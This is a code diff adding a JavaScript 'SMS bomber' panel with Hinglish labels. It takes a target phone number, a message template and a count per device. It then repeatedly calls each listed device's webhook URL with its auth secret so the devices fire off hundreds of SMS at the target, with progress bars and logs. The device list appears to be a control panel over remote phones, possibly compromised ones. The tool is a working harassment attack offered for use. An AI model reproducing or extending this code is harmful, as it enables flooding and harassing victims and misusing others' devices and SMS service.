+   +'<textarea id="bmbMsg" class="bmb-in bmb-ta" placeholder="Custom SMS yaha likho…">Test message {n}</textarea>'
+   +'<div class="bmb-presets"><button data-msg="Test message {n}">Test {n}</button><button data-msg="Hello from FRANKEY {n}">Hello</button><button data-msg="OTP test code {n}">OTP</button></div>'
+   +'<div class="bmb-row2"><div><div class="bmb-lbl">SMS per device</div><input id="bmbCount" class="bmb-in" type="number" min="1" max="999" value="5"></div>'
+   +'<div><div class="bmb-lbl">Delay</div><select id="bmbDelay" class="bmb-in"><option value="1000">1.0s</option><option value="1500" selected>1.5s</option><option value="2500">2.5s</option><option value="4000">4.0s</option><option value="8000">8.0s</option></select></div></div>'
+   +'<div class="bmb-tools"><span class="bmb-lbl" style="margin:0">Devices</span><span class="sp"></span>'
+   +'<button class="bmb-mini" id="bmbAll">ALL</button><button class="bmb-mini" id="bmbOnline">ONLINE</button><button class="bmb-mini" id="bmbNone">NONE</button></div>'
+   +'<div class="bmb-list" id="bmbList">'+dl+'</div>'
+   +'<div class="bmb-sum" id="bmbSum">—</div><div class="bmb-bar" id="bmbBar"><div id="bmbBarIn"></div></div>'
+   +'<div class="bmb-acts"><button class="bmb-go" id="bmbGo">Start Bomb</button><button class="bmb-stop" id="bmbStop" disabled>Stop</button></div>'
+   +'<div class="bmb-log" id="bmbLog"></div></div>';
+  document.body.appendChild(ov);
+
+  EL={to:document.getElementById('bmbTo'),msg:document.getElementById('bmbMsg'),count:document.getElementById('bmbCount'),
+      delay:document.getElementById('bmbDelay'),list:document.getElementById('bmbList'),sum:document.getElementById('bmbSum'),
+      bar:document.getElementById('bmbBar'),barIn:document.getElementById('bmbBarIn'),log:document.getElementById('bmbLog'),
+      go:document.getElementById('bmbGo'),stop:document.getElementById('bmbStop')};
+
+  document.getElementById('bmbX').onclick=closeBomber;
+  ov.onclick=function(e){if(e.target===ov)closeBomber()};
+  document.getElementById('bmbPaste').onclick=async function(){
+    try{var t=await navigator.clipboard.readText(); if(!t){tL('Clipboard khali','warn');return} EL.to.value=t.trim(); tL('Pasted','ok')}
+    catch(e){EL.to.focus();tL('Long-press karke paste karo','warn')}
+  };
+  ov.querySelectorAll('[data-msg]').forEach(function(b){
+    b.onclick=function(){EL.msg.value=this.getAttribute('data-msg')};
+  });
+  document.getElementById('bmbAll').onclick=function(){setChecks(function(){return true})};
+  document.getElementById('bmbOnline').onclick=function(){setChecks(function(d){return d.online})};
+  document.getElementById('bmbNone').onclick=function(){setChecks(function(){return false})};
+  EL.list.onchange=updateSum;
+  EL.count.oninput=updateSum;
+  EL.go.onclick=start;
+  EL.stop.onclick=function(){ST.abort=true;tL('Stopping…','warn');EL.stop.disabled=true};
+  updateSum();
+}
+
+function setChecks(fn){
+  EL.list.querySelectorAll('input[data-i]').forEach(function(cb){
+    var d=ST.devs[parseInt(cb.getAttribute('data-i'),10)];
+    cb.checked=!!(d&&fn(d));
+  });
+  updateSum();
+}
+function chosen(){
+  var out=[];
+  EL.list.querySelectorAll('input[data-i]').forEach(function(cb){
+    if(!cb.checked)return;
+    var d=ST.devs[parseInt(cb.getAttribute('data-i'),10)];
+    if(d)out.push(d);
+  });
+  return out;
+}
+function updateSum(){
+  var n=chosen().length, c=Math.max(1,parseInt(EL.count.value,10)||1);
+  var t=n*c;
+  EL.sum.innerHTML='<b>'+n+'</b> device × <b>'+c+'</b> SMS = <b>'+t+'</b> total SMS';
+}
+
+async function sendOne(dev,target,text){
+  var rid='bmb-'+Date.now()+'-'+Math.floor(Math.random()*9999);
+  var u=dev.url+'/clients/'+encodeURIComponent(dev.id)+'/webhookEvent/sendSms.json?auth='+encodeURIComponent(dev.sec);
+  var r=await fetch(u,{method:'PUT',cache:'no-store',headers:{'Content-Type':'application/json'},
+    body:JSON.stringify({from:dev.slot+1,fromNumber:dev.num||'',to:target,message:text,isSended:false,
+      requestId:rid,simSlot:dev.slot,simSlotIndex:dev.slot,sim:dev.slot,slot:dev.slot,time:Date.now()})});
+  if(!r.ok)throw new Error('HTTP '+r.status);
+  for(var i=0;i<10;i++){
+    await sleep(650);
+    if(ST.abort)return 'stopped';
+    try{
+      var g=await fetch(u+(u.indexOf('?')>-1?'&':'?')+'_t='+Date.now(),{cache:'no-store'});
+      if(!g.ok)continue;
+      var v=await g.json();
+      if(v===null||v===undefined)return 'delivered';
+      if(typeof v==='object'&&v.requestId!==rid)return 'delivered';
+    }catch(e){}
+  }
+  return 'queued';
+}
+
+function logRow(dev,status,text){
+  var cls=status==='ok'?'ok':(status==='fail'?'fail':'q');
+  var label=status==='ok'?'SENT':(status==='fail'?'FAIL':(status==='stop'?'STOP':'QUEUE'));
+  var row=document.createElement('div');
+  row.className='bmb-li '+cls;
+  row.innerHTML='<span class="t">'+nowT()+'</span><span class="n">'+esc(dev.name)+'</span><span class="s">'+label+'</span><span class="m">'+esc(text||'')+'</span>';
+  EL.log.insertBefore(row,EL.log.firstChild);
+  while(EL.log.children.length>250)EL.log.removeChild(EL.log.lastChild);
+}
+function refreshBar(){
+  var pct=ST.total?Math.round(ST.done/ST.total*100):0;
+  EL.barIn.style.width=pct+'%';
+  EL.sum.innerHTML='<b>'+ST.ok+'</b> sent · <b>'+ST.fail+'</b> fail · <b>'+(ST.total-ST.done)+'</b> left · '+pct+'%';
+}
+
+async function chain(dev,count,target,tpl,delay){
+  for(var i=1;i<=count;i++){
+    if(ST.abort)return;
+    var text=tpl.split('{n}').join(String(i)).split('{total}').join(String(count)).split('{dev}').join(dev.name);
+    try{
+      var res=await sendOne(dev,target,text);
+      if(res==='stopped'){return}
+      if(res==='delivered'){ST.ok++;logRow(dev,'ok',text)}
+      else{ST.ok++;logRow(dev,'q',text)}
+    }catch(e){
+      ST.fail++; logRow(dev,'fail',e.message);
+    }
+    ST.done++; refreshBar();
+    if(ST.abort)return;
+    await sleep(delay);
+  }
+}
+
+async function start(){
+  var target=norm(EL.to.value);
+  if(digits(target).length<10){tL('Sahi target number daalo','err');EL.to.focus();return}
+  var devs=chosen();
+  if(!devs.length){tL('Kam se kam ek device chuno','err');return}
+  var count=Math.max(1,Math.min(999,parseInt(EL.count.value,10)||1));
+  var delay=parseInt(EL.delay.value,10)||1500;
+  var tpl=(EL.msg.value||'').trim()||'Test message {n}';
+
+  ST.running=true; ST.abort=false; ST.total=devs.length*count; ST.done=0; ST.ok=0; ST.fail=0;
+  EL.log.innerHTML=''; EL.go.disabled=true; EL.stop.disabled=false; EL.bar.classList.add('on');
+  EL.to.disabled=true; EL.count.disabled=true; EL.msg.disabled=true; EL.delay.disabled=true;
+  refreshBar();
+  tL('Bomb chalu — '+ST.total+' SMS','ok');
+
+  devs.forEach(function(d){ chain(d,count,target,tpl,delay) });
+
+  var wait=setInterval(function(){
+    if(!document.getElementById('bmbOv')){clearInterval(wait);return}
+    if(ST.done>=ST.total||ST.abort){
+      clearInterval(wait);
+      ST.running=false;
+      EL.go.disabled=false; EL.stop.disabled=true;
+      EL.to.disabled=false; EL.count.disabled=false; EL.msg.disabled=false; EL.delay.disabled=false;
+      refreshBar();
+      EL.sum.innerHTML='<b>'+ST.ok+'</b> sent · <b>'+ST.fail+'</b> fail · DONE';
+      tL('Bomb khatam — '+ST.ok+' sent / '+ST.fail+' fail', ST.fail?'warn':'ok');
+    }
+  },700);
+}
+
+document.addEventListener('click',function(e){
+  var b=e.target.closest('#bomberBtn');
+  if(!b)return;
+  e.preventDefault();
+  openBomber();
+});
+})();
+</script>
